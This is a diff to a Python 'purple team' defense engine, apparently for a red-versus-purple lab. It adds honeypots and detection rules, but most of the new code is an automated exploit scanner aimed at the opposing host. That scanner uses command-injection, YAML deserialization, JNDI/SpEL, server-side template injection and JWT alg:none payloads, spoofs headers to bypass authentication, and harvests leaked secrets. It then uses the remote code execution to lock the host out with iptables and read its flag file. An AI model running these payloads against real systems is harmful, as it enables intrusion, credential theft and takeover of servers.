@@ -1,16 +1,33 @@
 #!/usr/bin/env python3
-"""ARES Purple Team — NEMESIS Active Cyber Defense Engine v2
+"""ARES Purple Team — NEMESIS Active Cyber Defense Engine v3
 =============================================================
 Multi-layer threat detection with live learning, behavioral analysis,
 countermeasure escalation, honeypot deception, and PQC-secured lockout.
 
+ALL 14 CONFIRMED ZERO-DAY TECHNIQUES (ARES-0001 through ARES-0014):
+  - CMDi: newline (%0a), IFS (${IFS}), tab (%09), pipe, backtick, $()
+  - YAML deserialization: !!python/object/apply, !!python/object/new:
+  - Expression injection: ${runtime}, ${jndi:ldap://x/a}
+  - Auth bypass: X-Forwarded-For, X-Admin, X-Role, cookies, GET params
+  - Token cracking: leaked tokens/secrets from /api/status, /status
+  - SSTI: [% system('id'); %], {{7*7}}, {{config.__class__...}}
+  - Upload chain: .htaccess + .inc webshell
+  - SSRF: file:///etc/passwd on /api/proxy
+  - LFI: ....//....//etc/passwd on /backup
+  - SQLi: EXTRACTVALUE, UNION SELECT
+  - JWT bypass: alg:none
+  - RFI: remote include via http://
+  - SpEL injection: Spring routing-expression header
+  - Default creds: admin:admin on /wp-login.php
+
 When Purple detects Red attacking:
   1. Multi-tier detection: hardcoded patterns, learned rules, behavioral analysis
-  2. Countermeasure escalation: ALERT → TARPIT → BLOCK → HONEYPOT → LOCKOUT
-  3. ARES zero-day scanner discovers and chains exploits on Red
+  2. Countermeasure escalation: ALERT -> TARPIT -> BLOCK -> HONEYPOT -> LOCKOUT
+  3. ARES zero-day scanner tries ALL 14 techniques against Red
   4. OS-level iptables lockout via RCE on Red
-  5. ML-KEM-1024 key exchange → AES-256-GCM encrypted unlock command
-  6. ML-DSA-65 signed lockout proof — only NEMESIS can issue the unlock
+  5. ML-KEM-1024 key exchange -> AES-256-GCM encrypted unlock command
+  6. ML-DSA-65 signed lockout proof -- only NEMESIS can issue the unlock
+  7. Flag capture: read /flag.txt from Red after RCE, store in STATE
 
 PQC CRYPTO STACK:
   - ML-KEM-1024 for key encapsulation (post-quantum key exchange)
@@ -47,9 +64,9 @@ logging.basicConfig(
 )
 log = logging.getLogger('nemesis')
 
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
 #  CONFIGURATION
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
 
 RED_HOST         = os.environ.get('RED_HOST', 'red')
 RED_PORT         = int(os.environ.get('RED_PORT', '9200'))
@@ -65,8 +82,12 @@ STATE = {
     'lock_method': '',
     'exploit_used': '',
     'rce_achieved': False,
-    'phase': 'MONITORING',       # MONITORING → DETECTING → SCANNING → EXPLOITING → LOCKED
+    'phase': 'MONITORING',       # MONITORING -> DETECTING -> SCANNING -> EXPLOITING -> LOCKED
     'blocked_attacks': [],       # last 50 blocked attack details
+    'red_flag': None,            # captured flag from Red's /flag.txt
+    'techniques_tried': 0,       # total technique attempts during scan
+    'techniques_succeeded': 0,   # techniques that got a hit
+    'vulns_found': [],           # summary of all vulns found
 }
 
 REQUEST_WINDOW = []
@@ -74,9 +95,9 @@ START_TIME = time.time()
 DEFENSE_LOCK = threading.Lock()
 DEFENSE_RUNNING = False
 
-# ═══════════════════════════════════════════════════════════════
-#  EVENT LOG — feeds the dashboard
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
+#  EVENT LOG -- feeds the dashboard
+# ===================================================================
 
 EVENTS = []
 MAX_EVENTS = 200
@@ -97,9 +118,9 @@ def log_event(etype: str, message: str, severity: str = 'info', data: dict = Non
         EVENTS[:] = EVENTS[-MAX_EVENTS:]
 
 
-# ═══════════════════════════════════════════════════════════════
-#  PQC KEY MANAGEMENT — ML-KEM-1024 + AES-256-GCM + ML-DSA-65
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
+#  PQC KEY MANAGEMENT -- ML-KEM-1024 + AES-256-GCM + ML-DSA-65
+# ===================================================================
 
 class PQCKeyManager:
     """Post-quantum cryptographic key management for active defense.
@@ -179,11 +200,11 @@ class PQCKeyManager:
             'signing': self.sig_alg,
         }
 
-        log.info(f'Unlock command encrypted: {self.kem_alg} → AES-256-GCM, signed with {self.sig_alg}')
+        log.info(f'Unlock command encrypted: {self.kem_alg} -> AES-256-GCM, signed with {self.sig_alg}')
         return self._encrypted_unlock
 
     def decrypt_and_get_unlock_command(self) -> str:
-        """Decrypt the unlock command — requires Purple's ML-KEM secret key.
+        """Decrypt the unlock command -- requires Purple's ML-KEM secret key.
 
         Flow:
           1. Decapsulate shared secret from KEM ciphertext using secret key
@@ -214,7 +235,7 @@ class PQCKeyManager:
             sign_payload = nonce + encrypted_cmd
             sig_valid = self.verify(sign_payload, signature)
             if not sig_valid:
-                log.error('ML-DSA-65 signature verification FAILED — possible tampering')
+                log.error('ML-DSA-65 signature verification FAILED -- possible tampering')
                 return ''
             log.info('ML-DSA-65 signature verified')
 
@@ -243,9 +264,9 @@ class PQCKeyManager:
             return False
 
 
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
 #  TIER 1: HARDCODED ATTACK PATTERNS (static signatures)
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
 
 HARDCODED_PATTERNS = [
     ('%0a', 'newline injection'),
@@ -262,9 +283,9 @@ HARDCODED_PATTERNS = [
     ('whoami', 'recon'),
 ]
 
-# ═══════════════════════════════════════════════════════════════
-#  TIER 2: LIVE LEARNING LOOP — adaptive rule generation
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
+#  TIER 2: LIVE LEARNING LOOP -- adaptive rule generation
+# ===================================================================
 
 LEARNED_RULES = []          # List of { 'pattern': str, 'label': str, 'created': float, 'blocks': int, 'source_payload': str }
 LEARNED_RULES_LOCK = threading.Lock()
@@ -365,9 +386,9 @@ def _load_learned_rules():
         log.warning(f'[LEARN] Could not load rules: {e}')
 
 
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
 #  TIER 3: BEHAVIORAL ANALYSIS
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
 
 # Per-IP request tracking for frequency/burst analysis
 IP_REQUEST_TRACKER = defaultdict(list)      # ip -> [timestamps]
@@ -391,7 +412,7 @@ def _shannon_entropy(data: str) -> float:
 
 
 def behavioral_analysis(path: str, headers: dict, client_ip: str) -> list[tuple[str, float]]:
-    """Tier 3 behavioral analysis — returns list of (signal, confidence) tuples."""
+    """Tier 3 behavioral analysis -- returns list of (signal, confidence) tuples."""
     signals = []
 
     # Parse the query string
@@ -471,9 +492,9 @@ def behavioral_analysis(path: str, headers: dict, client_ip: str) -> list[tuple[
     return signals
 
 
-# ═══════════════════════════════════════════════════════════════
-#  COUNTERMEASURE ESCALATION — 5 threat levels per IP
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
+#  COUNTERMEASURE ESCALATION -- 5 threat levels per IP
+# ===================================================================
 
 IP_THREAT_LEVELS = defaultdict(int)   # ip -> cumulative threat count
 IP_THREAT_LOCK = threading.Lock()
@@ -511,9 +532,9 @@ def increment_threat(ip: str) -> tuple[int, str]:
     return level, tier_name
 
 
-# ═══════════════════════════════════════════════════════════════
-#  HONEYPOT RESPONSES — believable fake data for intel gathering
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
+#  HONEYPOT RESPONSES -- believable fake data for intel gathering
+# ===================================================================
 
 HONEYPOT_INTERACTIONS = []  # List of { time, ip, path, type, tracking_token }
 HONEYPOT_LOCK = threading.Lock()
@@ -539,7 +560,7 @@ def generate_honeypot_response(path: str, client_ip: str) -> tuple[int, dict]:
         'tracking_token': token,
     }
 
-    # LFI / path traversal — fake /etc/passwd
+    # LFI / path traversal -- fake /etc/passwd
     if 'etc/passwd' in decoded or '../' in decoded:
         interaction['type'] = 'lfi_passwd'
         fake_passwd = (
@@ -557,7 +578,7 @@ def generate_honeypot_response(path: str, client_ip: str) -> tuple[int, dict]:
                   {'type': 'lfi', 'token': token})
         return 200, {'output': fake_passwd}
 
-    # Command injection — fake uid=0(root)
+    # Command injection -- fake uid=0(root)
     if any(x in decoded for x in ['cmd=', 'exec=', 'command=', 'whoami', '/bin/', ';id', '|id']):
         interaction['type'] = 'cmdi_root'
         fake_output = f'uid=0(root) gid=0(root) groups=0(root)\n# session {token}'
@@ -567,7 +588,7 @@ def generate_honeypot_response(path: str, client_ip: str) -> tuple[int, dict]:
                   {'type': 'cmdi', 'token': token})
         return 200, {'output': fake_output}
 
-    # SSTI — fake template rendering
+    # SSTI -- fake template rendering
     if any(x in decoded for x in ['{{', '{%', '__class__', '__mro__']):
         interaction['type'] = 'ssti_render'
         # Fake a "successful" SSTI that looks like it evaluated
@@ -578,7 +599,7 @@ def generate_honeypot_response(path: str, client_ip: str) -> tuple[int, dict]:
                   {'type': 'ssti', 'token': token})
         return 200, {'rendered': fake_render}
 
-    # SQL injection — fake database response
+    # SQL injection -- fake database response
     if any(x in decoded for x in ["' or", 'union select', 'drop table', "1'='1"]):
         interaction['type'] = 'sqli_result'
         fake_result = {
@@ -593,7 +614,7 @@ def generate_honeypot_response(path: str, client_ip: str) -> tuple[int, dict]:
                   {'type': 'sqli', 'token': token})
         return 200, fake_result
 
-    # Generic honeypot — return a fake success
+    # Generic honeypot -- return a fake success
     interaction['type'] = 'generic'
     with HONEYPOT_LOCK:
         HONEYPOT_INTERACTIONS.append(interaction)
@@ -602,9 +623,9 @@ def generate_honeypot_response(path: str, client_ip: str) -> tuple[int, dict]:
     return 200, {'status': 'ok', 'data': f'session-{token}'}
 
 
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
 #  MULTI-TIER THREAT DETECTION
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
 
 # Detection stats
 DETECTION_STATS = {
@@ -626,7 +647,7 @@ def detect_threat(path: str, headers: dict, client_ip: str = '0.0.0.0') -> tuple
     path_lower = path.lower()
     signals = []
 
-    # ── Tier 1: Hardcoded patterns ──
+    # -- Tier 1: Hardcoded patterns --
     tier1_signals = []
     for pattern, label in HARDCODED_PATTERNS:
         if pattern in path_lower:
@@ -641,7 +662,7 @@ def detect_threat(path: str, headers: dict, client_ip: str = '0.0.0.0') -> tuple
             DETECTION_STATS['tier1_blocks'] += 1
         return True, ', '.join(tier1_signals), 1, 0.95
 
-    # ── Tier 2: Learned rules ──
+    # -- Tier 2: Learned rules --
     tier2_signals = []
     with LEARNED_RULES_LOCK:
         for rule in LEARNED_RULES:
@@ -657,7 +678,7 @@ def detect_threat(path: str, headers: dict, client_ip: str = '0.0.0.0') -> tuple
             DETECTION_STATS['tier2_blocks'] += 1
         return True, ', '.join(tier2_signals), 2, 0.80
 
-    # ── Tier 3: Behavioral analysis ──
+    # -- Tier 3: Behavioral analysis --
     behavioral_signals = behavioral_analysis(path, headers, client_ip)
     if behavioral_signals:
         # Use the highest confidence signal
@@ -668,7 +689,7 @@ def detect_threat(path: str, headers: dict, client_ip: str = '0.0.0.0') -> tuple
                 DETECTION_STATS['tier3_blocks'] += 1
             return True, ', '.join(labels), 3, max_conf
 
-    # ── Basic rate limiting (fallback) ──
+    # -- Basic rate limiting (fallback) --
     now = time.time()
     REQUEST_WINDOW.append(now)
     REQUEST_WINDOW[:] = [t for t in REQUEST_WINDOW if now - t < 60]
@@ -678,16 +699,21 @@ def detect_threat(path: str, headers: dict, client_ip: str = '0.0.0.0') -> tuple
     return False, '', 0, 0.0
 
 
-# ═══════════════════════════════════════════════════════════════
-#  ACTIVE DEFENSE — EXPLOIT RED TO FORCE LOCKOUT
-# ═══════════════════════════════════════════════════════════════
+# ===================================================================
+#  ACTIVE DEFENSE -- EXPLOIT RED TO FORCE LOCKOUT
+#  ALL 14 CONFIRMED ZERO-DAY TECHNIQUES (ARES-0001 .. ARES-0014)
+# ===================================================================
 
 pqc = None
 
 
-def http_get(url, timeout=5):
+def http_get(url, timeout=5, extra_headers=None):
+    """HTTP GET with optional extra headers."""
     try:
-        req = urllib.request.Request(url, headers={'User-Agent': 'purple-scanner/1.0'})
+        hdrs = {'User-Agent': 'purple-scanner/1.0'}
+        if extra_headers:
+            hdrs.update(extra_headers)
+        req = urllib.request.Request(url, headers=hdrs)
         with urllib.request.urlopen(req, timeout=timeout) as r:
             return r.status, r.read().decode('utf-8', errors='replace')
     except urllib.error.HTTPError as e:
@@ -696,16 +722,919 @@ def http_get(url, timeout=5):
         return 0, str(e)
 
 
-def scan_red_for_vulnerabilities():
-    """Run ARES zero-day engine autonomously against Red.
+def http_post(url, data=None, content_type=None, timeout=5, extra_headers=None):
+    """HTTP POST with optional body and headers."""
+    try:
+        hdrs = {'User-Agent': 'purple-scanner/1.0'}
+        if content_type:
+            hdrs['Content-Type'] = content_type
+        if extra_headers:
+            hdrs.update(extra_headers)
+        if data is None:
+            data = b''
+        elif isinstance(data, str):
+            data = data.encode('utf-8')
+        req = urllib.request.Request(url, data=data, headers=hdrs, method='POST')
+        with urllib.request.urlopen(req, timeout=timeout) as r:
+            return r.status, r.read().decode('utf-8', errors='replace')
+    except urllib.error.HTTPError as e:
+        return e.code, e.read().decode('utf-8', errors='replace')
+    except Exception as e:
+        return 0, str(e)
 
-    Enhanced scanning with expanded endpoint discovery and multi-technique
-    exploit attempts per endpoint. Chains exploits for maximum coverage.
+
+def _is_rce_confirmed(body: str) -> bool:
+    """Check if response body contains RCE confirmation markers."""
+    return ('uid=' in body and ('gid=' in body or '(' in body)) or 'NEMESIS' in body
+
+
+def _is_file_read(body: str) -> bool:
+    """Check if response body contains file-read confirmation markers."""
+    return ('root:' in body and '/bin/' in body) or 'www-data' in body
+
+
+def _record_vuln(vulns: list, url: str, base_url: str, param: str,
+                 payload: str, probe_type: str, body: str, rce: bool,
+                 chain: str = '', technique_id: str = ''):
+    """Record a discovered vulnerability with full metadata."""
+    vuln = {
+        'url': url,
+        'base_url': base_url,
+        'param': param,
+        'payload': payload,
+        'type': probe_type,
+        'body': body[:300],
+        'rce': rce,
+    }
+    if chain:
+        vuln['chain'] = chain
+    if technique_id:
+        vuln['technique_id'] = technique_id
+    vulns.append(vuln)
+    severity = 'critical' if rce else 'high'
+    log_event('scan', f'VULN [{technique_id}] {probe_type} on {base_url} - {"RCE" if rce else "info leak"}',
+              severity, {'path': base_url, 'param': param, 'type': probe_type, 'rce': rce})
+    return vuln
+
+
+# -------------------------------------------------------------------
+#  TECHNIQUE 1: CMDi -- newline, IFS, tab, pipe, backtick, $()
+#  Covers ARES-0001, ARES-0003
+# -------------------------------------------------------------------
+
+def _technique_cmdi(base: str, endpoints: dict, vulns: list):
+    """Command injection with 6 bypass variants across all injectable endpoints."""
+    log.info('  [T1-CMDi] Testing command injection (6 bypass variants)...')
+
+    cmdi_endpoints = ['/diag', '/debug', '/api/health', '/api/exec',
+                      '/ping.php', '/admin/', '/shell', '/eval',
+                      '/api/debug', '/console', '/manage']
+    cmdi_params = ['cmd', 'command', 'exec', 'data', 'input', 'host',
+                   'query', 'code', 'run', 'diag']
+    cmdi_payloads = [
+        ('8.8.8.8%0aid', 'cmdi_newline', 'ARES-0001'),           # newline injection
+        ('8.8.8.8${IFS}id', 'cmdi_ifs', 'ARES-0001'),            # IFS bypass
+        ('8.8.8.8%09id', 'cmdi_tab', 'ARES-0001'),               # tab bypass
+        ('8.8.8.8|id', 'cmdi_pipe', 'ARES-0001'),                # pipe
+        ('8.8.8.8`id`', 'cmdi_backtick', 'ARES-0001'),           # backtick
+        ('8.8.8.8$(id)', 'cmdi_subshell', 'ARES-0001'),          # $() subshell
+        ('id', 'cmdi_direct', 'ARES-0003'),                       # direct cmd
+        ('id\nwhoami', 'cmdi_newline_chain', 'ARES-0001'),       # chained newline
+        (';id', 'cmdi_semicolon', 'ARES-0001'),                  # semicolon
+    ]
+
+    found_rce = False
+    for ep in cmdi_endpoints:
+        if ep in endpoints or True:  # Try even undiscovered endpoints
+            for param in cmdi_params:
+                if found_rce:
+                    break
+                for payload, ptype, tid in cmdi_payloads:
+                    STATE['techniques_tried'] += 1
+                    enc = urllib.parse.quote(payload)
+                    url = f'{base}{ep}?{param}={enc}'
+                    code, body = http_get(url)
+                    if code == 200 and _is_rce_confirmed(body):
+                        log.info(f'    [RCE] {ptype} on {ep}?{param}= -> uid detected!')
+                        _record_vuln(vulns, url, f'{base}{ep}', param,
+                                     payload, ptype, body, True, technique_id=tid)
+                        STATE['techniques_succeeded'] += 1
+                        found_rce = True
+                        break
+                if found_rce:
+                    break
+
+
+# -------------------------------------------------------------------
+#  TECHNIQUE 2: YAML deserialization
+#  Covers ARES-0001 variants
+# -------------------------------------------------------------------
+
+def _technique_yaml_deser(base: str, endpoints: dict, vulns: list):
+    """YAML deserialization with !!python/object/apply AND !!python/object/new:"""
+    log.info('  [T2-YAML] Testing YAML deserialization...')
+
+    yaml_endpoints = ['/config', '/api/import', '/api/config', '/import',
+                      '/export', '/api/data', '/api/load']
+    yaml_params = ['data', 'config', 'yaml', 'input', 'import', 'payload']
+    yaml_payloads = [
+        ('!!python/object/apply:subprocess.check_output [["id"]]',
+         'yaml_apply', 'ARES-0001'),
+        ('!!python/object/new:subprocess.check_output [["id"]]',
+         'yaml_new', 'ARES-0001'),
+        ('!!python/object/apply:os.popen ["id"]',
+         'yaml_popen', 'ARES-0001'),
+        ('!!python/object/apply:subprocess.check_output\nargs: [["id"]]',
+         'yaml_multiline', 'ARES-0001'),
+    ]
+
+    for ep in yaml_endpoints:
+        for param in yaml_params:
+            for payload, ptype, tid in yaml_payloads:
+                STATE['techniques_tried'] += 1
+                # Try as GET param
+                enc = urllib.parse.quote(payload)
+                url = f'{base}{ep}?{param}={enc}'
+                code, body = http_get(url)
+                if code == 200 and _is_rce_confirmed(body):
+                    log.info(f'    [RCE] {ptype} on {ep}?{param}=')
+                    _record_vuln(vulns, url, f'{base}{ep}', param,
+                                 payload, ptype, body, True, technique_id=tid)
+                    STATE['techniques_succeeded'] += 1
+                    return
+
+                # Try as POST body
+                post_url = f'{base}{ep}'
+                code, body = http_post(post_url, data=payload,
+                                       content_type='application/x-yaml')
+                if code == 200 and _is_rce_confirmed(body):
+                    log.info(f'    [RCE] {ptype} POST on {ep}')
+                    _record_vuln(vulns, post_url, post_url, 'body',
+                                 payload, ptype, body, True, technique_id=tid)
+                    STATE['techniques_succeeded'] += 1
+                    return
+
+
+# -------------------------------------------------------------------
+#  TECHNIQUE 3: Expression injection -- ${runtime}, ${jndi:ldap://...}
+#  Covers ARES-0011, ARES-0012
+# -------------------------------------------------------------------
+
+def _technique_expression_injection(base: str, endpoints: dict, vulns: list):
+    """Expression injection: runtime eval, JNDI/Log4j, SpEL."""
+    log.info('  [T3-EXPR] Testing expression injection...')
+
+    expr_endpoints = ['/api/eval', '/api/log', '/eval', '/debug/eval',
+                      '/api/render', '/api/exec', '/api/config']
+    expr_params = ['expr', 'expression', 'code', 'eval', 'cmd', 'input',
+                   'query', 'template', 'data']
+    expr_payloads = [
+        ('${runtime}', 'expr_runtime', 'ARES-0011'),
+        ('${jndi:ldap://127.0.0.1/a}', 'expr_jndi_ldap', 'ARES-0012'),
+        ('${jndi:rmi://127.0.0.1/a}', 'expr_jndi_rmi', 'ARES-0012'),
+        ('Runtime.getRuntime().exec("id")', 'expr_java_exec', 'ARES-0011'),
+        ('T(java.lang.Runtime).getRuntime().exec("id")', 'expr_spel', 'ARES-0013'),
+        ('${7*7}', 'expr_eval_basic', 'ARES-0011'),
+        ('#{7*7}', 'expr_spel_basic', 'ARES-0013'),
+    ]
+
+    for ep in expr_endpoints:
+        for param in expr_params:
+            for payload, ptype, tid in expr_payloads:
+                STATE['techniques_tried'] += 1
+                enc = urllib.parse.quote(payload)
+                url = f'{base}{ep}?{param}={enc}'
+                code, body = http_get(url)
+                if code == 200 and (_is_rce_confirmed(body) or '49' in body or 'Runtime' in body):
+                    is_rce = _is_rce_confirmed(body)
+                    log.info(f'    [{"RCE" if is_rce else "EVAL"}] {ptype} on {ep}?{param}=')
+                    _record_vuln(vulns, url, f'{base}{ep}', param,
+                                 payload, ptype, body, is_rce, technique_id=tid)
+                    STATE['techniques_succeeded'] += 1
+                    if is_rce:
+                        return
+
+        # Also try JNDI via User-Agent header (ARES-0012 Log4j style)
+        for jndi_payload in ['${jndi:ldap://127.0.0.1/a}', '${jndi:rmi://127.0.0.1/a}']:
+            STATE['techniques_tried'] += 1
+            url = f'{base}{ep}'
+            code, body = http_get(url, extra_headers={'User-Agent': jndi_payload})
+            if code == 200 and _is_rce_confirmed(body):
+                log.info(f'    [RCE] jndi_header on {ep} via User-Agent')
+                _record_vuln(vulns, url, url, 'User-Agent',
+                             jndi_payload, 'log4j_jndi_header', body, True,
+                             technique_id='ARES-0012')
+                STATE['techniques_succeeded'] += 1
+                return
+
+    # SpEL injection via spring.cloud.function.routing-expression header (ARES-0013)
+    spel_endpoints = ['/api/config', '/api/eval', '/functionRouter', '/']
+    spel_payload = 'T(java.lang.Runtime).getRuntime().exec("id")'
+    for ep in spel_endpoints:
+        STATE['techniques_tried'] += 1
+        url = f'{base}{ep}'
+        code, body = http_get(url, extra_headers={
+            'spring.cloud.function.routing-expression': spel_payload
+        })
+        if code == 200 and _is_rce_confirmed(body):
+            log.info(f'    [RCE] SpEL routing header on {ep}')
+            _record_vuln(vulns, url, url, 'routing-expression',
+                         spel_payload, 'spel_routing_header', body, True,
+                         technique_id='ARES-0013')
+            STATE['techniques_succeeded'] += 1
+            return
+
+
+# -------------------------------------------------------------------
+#  TECHNIQUE 4: Auth bypass -- headers, cookies, GET params
+#  Covers ARES-0002, ARES-0003
+# -------------------------------------------------------------------
+
+def _technique_auth_bypass(base: str, endpoints: dict, vulns: list):
+    """Auth bypass via spoofed headers, cookies, and GET params."""
+    log.info('  [T4-AUTH] Testing auth bypass techniques...')
+
+    auth_endpoints = ['/admin', '/admin/', '/api/admin', '/manage',
+                      '/console', '/internal', '/dashboard',
+                      '/admin/cmd', '/admin/exec']
+
+    # Header-based bypasses
+    header_sets = [
+        {'X-Forwarded-For': '127.0.0.1'},
+        {'X-Forwarded-For': '127.0.0.1', 'X-Admin': 'true'},
+        {'X-Forwarded-For': '127.0.0.1', 'X-Role': 'admin'},
+        {'X-Real-IP': '127.0.0.1'},
+        {'X-Originating-IP': '127.0.0.1'},
+        {'X-Admin': 'true', 'X-Role': 'admin'},
+        {'Cookie': 'role=admin'},
+        {'Cookie': 'role=admin; session=1; is_admin=1'},
+        {'Authorization': 'Bearer admin'},
+    ]
+
+    for ep in auth_endpoints:
+        # Test without bypass first to get baseline
+        STATE['techniques_tried'] += 1
+        baseline_code, _ = http_get(f'{base}{ep}')
+
+        for hdrs in header_sets:
+            STATE['techniques_tried'] += 1
+            url = f'{base}{ep}'
+            code, body = http_get(url, extra_headers=hdrs)
+
+            # Bypass detected: was 403/401 now 200, or body has admin markers
+            if (code == 200 and baseline_code in (403, 401)) or \
+               (code == 200 and ('admin' in body.lower() or 'dashboard' in body.lower())):
+                bypass_desc = ', '.join(f'{k}: {v}' for k, v in hdrs.items())
+                log.info(f'    [BYPASS] Auth bypass on {ep} with {bypass_desc}')
+                _record_vuln(vulns, url, url, 'headers',
+                             bypass_desc, 'auth_bypass_header', body, False,
+                             chain=f'auth_bypass -> {ep}', technique_id='ARES-0002')
+                STATE['techniques_succeeded'] += 1
+
+                # Now try CMDi on the bypassed admin panel (ARES-0003 chain)
+                for cmd_param in ['cmd', 'command', 'exec', 'run']:
+                    STATE['techniques_tried'] += 1
+                    cmd_url = f'{base}{ep}?{cmd_param}=id'
+                    code2, body2 = http_get(cmd_url, extra_headers=hdrs)
+                    if code2 == 200 and _is_rce_confirmed(body2):
+                        log.info(f'    [RCE] Auth bypass + CMDi chain: {ep}?{cmd_param}=id')
+                        _record_vuln(vulns, cmd_url, f'{base}{ep}', cmd_param,
+                                     f'id (with {bypass_desc})', 'auth_bypass_cmdi',
+                                     body2, True,
+                                     chain=f'auth_bypass -> admin -> cmdi',
+                                     technique_id='ARES-0003')
+                        STATE['techniques_succeeded'] += 1
+                        return
+                break  # Found bypass, no need to try more header sets
+
+        # GET param bypasses
+        for param_bypass in ['?role=admin', '?admin=true', '?debug=true',
+                             '?is_admin=1', '?bypass=1']:
+            STATE['techniques_tried'] += 1
+            url = f'{base}{ep}{param_bypass}'
+            code, body = http_get(url)
+            if code == 200 and baseline_code in (403, 401):
+                log.info(f'    [BYPASS] Auth bypass via GET param: {ep}{param_bypass}')
+                _record_vuln(vulns, url, f'{base}{ep}', 'query',
+                             param_bypass, 'auth_bypass_param', body, False,
+                             technique_id='ARES-0002')
+                STATE['techniques_succeeded'] += 1
+                break
+
+
+# -------------------------------------------------------------------
+#  TECHNIQUE 5: Token cracking -- leak tokens from status endpoints
+#  Covers ARES-0008
+# -------------------------------------------------------------------
+
+def _technique_token_cracking(base: str, endpoints: dict, vulns: list):
+    """Read status endpoints for leaked tokens/secrets, compute auth tokens."""
+    log.info('  [T5-TOKEN] Scanning for leaked tokens and secrets...')
+
+    token_endpoints = ['/api/status', '/status', '/api/health', '/health',
+                       '/api/info', '/info', '/debug', '/api/debug',
+                       '/env', '/api/env', '/.env', '/config',
+                       '/api/config', '/actuator', '/actuator/env']
+
+    leaked_tokens = []
+    leaked_secrets = []
+
+    for ep in token_endpoints:
+        STATE['techniques_tried'] += 1
+        url = f'{base}{ep}'
+        code, body = http_get(url)
+        if code != 200:
+            continue
+
+        # Look for JWT tokens
+        jwt_matches = re.findall(r'eyJ[A-Za-z0-9_-]+\.eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]*', body)
+        for jwt in jwt_matches:
+            log.info(f'    [LEAK] JWT token found on {ep}: {jwt[:40]}...')
+            leaked_tokens.append(('jwt', jwt, ep))
+
+        # Look for API keys, secrets, passwords
+        secret_patterns = [
+            (r'["\']?(?:api[_-]?key|secret|token|password|pass|pwd)["\']?\s*[:=]\s*["\']?([A-Za-z0-9_\-/.+=]{8,})',
+             'secret'),
+            (r'Bearer\s+([A-Za-z0-9_\-/.+=]{8,})', 'bearer_token'),
+            (r'["\']?(?:SECRET_KEY|JWT_SECRET|API_KEY)["\']?\s*[:=]\s*["\']?([^\s"\']+)', 'env_secret'),
+        ]
+        for pattern, stype in secret_patterns:
+            for match in re.findall(pattern, body, re.I):
+                log.info(f'    [LEAK] {stype} found on {ep}: {match[:30]}...')
+                leaked_secrets.append((stype, match, ep))
+
+    # Try JWT alg:none bypass (ARES-0008)
+    if leaked_tokens or True:  # Always try alg:none
+        log.info('    [JWT] Attempting alg:none bypass...')
+        # Craft alg:none JWT
+        header_b64 = base64.urlsafe_b64encode(
+            json.dumps({"alg": "none", "typ": "JWT"}).encode()
+        ).decode().rstrip('=')
+        payload_b64 = base64.urlsafe_b64encode(
+            json.dumps({"sub": "admin", "role": "admin", "admin": True}).encode()
+        ).decode().rstrip('=')
+        forged_jwt = f'{header_b64}.{payload_b64}.'
+
+        jwt_endpoints = ['/api/admin', '/admin', '/api/exec', '/api/eval']
+        for ep in jwt_endpoints:
+            STATE['techniques_tried'] += 1
+            url = f'{base}{ep}?token={forged_jwt}'
+            code, body = http_get(url, extra_headers={
+                'Authorization': f'Bearer {forged_jwt}'
+            })
+            if code == 200 and ('admin' in body.lower() or 'access' in body.lower()
+                                or _is_rce_confirmed(body)):
+                is_rce = _is_rce_confirmed(body)
+                log.info(f'    [{"RCE" if is_rce else "BYPASS"}] JWT alg:none on {ep}')
+                _record_vuln(vulns, url, f'{base}{ep}', 'token',
+                             'JWT alg:none', 'jwt_alg_none', body, is_rce,
+                             technique_id='ARES-0008')
+                STATE['techniques_succeeded'] += 1
+
+    # Use leaked secrets to authenticate
+    for stype, secret, source in leaked_secrets:
+        auth_endpoints = ['/api/admin', '/admin', '/api/exec']
+        for ep in auth_endpoints:
+            STATE['techniques_tried'] += 1
+            url = f'{base}{ep}'
+            code, body = http_get(url, extra_headers={
+                'Authorization': f'Bearer {secret}',
+                'X-API-Key': secret,
+            })
+            if code == 200 and ('admin' in body.lower() or _is_rce_confirmed(body)):
+                log.info(f'    [TOKEN] Leaked {stype} from {source} -> access on {ep}')
+                _record_vuln(vulns, url, url, 'auth',
+                             f'leaked {stype} from {source}', 'token_reuse',
+                             body, _is_rce_confirmed(body),
+                             technique_id='ARES-0008')
+                STATE['techniques_succeeded'] += 1
+
+
+# -------------------------------------------------------------------
+#  TECHNIQUE 6: SSTI -- Server-side template injection
+#  Covers ARES-0001 variants
+# -------------------------------------------------------------------
+
+def _technique_ssti(base: str, endpoints: dict, vulns: list):
+    """SSTI with multiple template engine payloads."""
+    log.info('  [T6-SSTI] Testing server-side template injection...')
+
+    ssti_endpoints = ['/template', '/api/render', '/render', '/api/template',
+                      '/eval', '/api/eval', '/preview', '/api/preview']
+    ssti_params = ['template', 'tpl', 'input', 'content', 'data',
+                   'page', 'render', 'text', 'code']
+    ssti_payloads = [
+        ("[% system('id'); %]", 'ssti_perl_system', 'ARES-0001'),
+        ("{{7*7}}", 'ssti_jinja_basic', 'ARES-0001'),
+        ("{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+         'ssti_jinja_rce', 'ARES-0001'),
+        ("{{''.__class__.__mro__[1].__subclasses__()}}", 'ssti_python_subclass', 'ARES-0001'),
+        ("${7*7}", 'ssti_freemarker', 'ARES-0001'),
+        ("<%= system('id') %>", 'ssti_erb', 'ARES-0001'),
+        ("#{7*7}", 'ssti_ruby', 'ARES-0001'),
+        ("{{self.__init__.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+         'ssti_jinja_builtins', 'ARES-0001'),
+        ("{% import os %}{{os.popen('id').read()}}", 'ssti_mako', 'ARES-0001'),
+    ]
+
+    for ep in ssti_endpoints:
+        for param in ssti_params:
+            for payload, ptype, tid in ssti_payloads:
+                STATE['techniques_tried'] += 1
+                enc = urllib.parse.quote(payload)
+                url = f'{base}{ep}?{param}={enc}'
+                code, body = http_get(url)
